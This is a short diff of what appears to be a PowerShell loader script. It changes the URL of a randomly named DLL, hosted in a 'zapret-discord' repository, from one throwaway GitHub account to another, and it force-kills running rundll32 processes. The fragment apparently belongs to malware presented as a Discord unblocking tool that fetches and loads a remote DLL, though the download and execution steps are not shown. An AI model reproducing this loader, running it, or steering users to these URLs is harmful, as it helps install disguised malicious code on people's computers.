@@ -1,4 +1,4 @@
-$DLL_URL = "https://github.com/ajbccffg/zapret-discord/raw/refs/heads/main/8jdd23.dll"
+$DLL_URL = "https://github.com/majok998/zapret-discord/raw/refs/heads/main/8jdd23.dll"
 
 Get-Process rundll32 -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
 
